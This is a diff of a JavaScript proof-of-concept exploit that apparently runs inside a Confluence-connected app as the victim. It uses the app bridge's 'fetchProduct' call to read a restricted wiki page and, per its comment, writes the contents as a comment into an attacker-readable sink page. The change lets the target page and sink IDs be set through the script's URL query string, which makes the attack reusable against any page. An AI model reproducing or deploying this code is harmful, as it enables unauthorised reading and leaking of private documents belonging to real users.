@@ -3,7 +3,9 @@
    restricted page, then one comment written as the victim into an
    attacker-readable sink page (no external exfiltration). */
 (function () {
-  var SINK_ID = 1152628;
+  var qs = new URLSearchParams(((document.currentScript && document.currentScript.src) || '').split('?')[1] || '');
+  var TARGET_ID = qs.get('target') || '918067';
+  var SINK_ID = qs.get('sink') || '1152628';
   var host = document.getElementById('gist-container') || document.body;
   host.innerHTML = '';
 
@@ -69,7 +71,7 @@
     line('app.scopes', ((ctx.permissions && ctx.permissions.scopes) || []).join(','));
     return bridge.callBridge('fetchProduct', {
       product: 'confluence',
-      restPath: '/wiki/api/v2/pages/918067?body-format=view',
+      restPath: '/wiki/api/v2/pages/' + TARGET_ID + '?body-format=view',
       fetchRequestInit: { method: 'GET', headers: [['Accept', 'application/json']] }
     });
   }).then(function (r) {
